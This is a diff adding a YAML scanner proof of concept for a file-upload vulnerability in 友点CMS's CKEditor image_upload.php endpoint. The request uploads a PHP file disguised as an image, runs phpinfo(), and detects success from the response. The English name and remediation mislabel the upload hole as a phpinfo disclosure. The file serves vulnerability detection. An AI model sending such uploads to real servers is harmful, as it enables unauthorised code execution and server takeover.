@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2607
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /Public/ckeditor/plugins/multiimage/dialogs/image_upload.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      --00content0boundary00
+      Content-Disposition: form-data; name="files"; filename="1.php"
+      Content-Type: image/jpg
+
+      <?php phpinfo();?>
+      --00content0boundary00--
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 友点CMS_image_upload.php_文件上传漏洞
+    Description: |-
+      友点CMS是一款高效且灵活的网站管理系统，它为用户提供了简单易用的界面和丰富的功能。无论是企业还是个人，都能通过友点CMS快速搭建出专业且美观的网站。该系统支持多种内容类型和自定义模板，方便用户按需调整。同时，它具备强大的SEO功能，能提升网站在搜索引擎中的排名。友点CMS还支持多语言设置，适应国际化需求。总的来说，友点CMS是网站建设的理想选择，既高效又易用。友点CMS建站系统image_upload.php 接口处存在文件上传漏洞，恶意攻击者可能会利用此漏洞上传恶意文件，从而获取服务器权限。
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: app="友点建站-CMS" ●特征
+  en:
+    Name: CMSimageuploadphp phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: CMSimageuploadphp
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/e3b361ba4817a114a0bfe62b2cb85e22
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
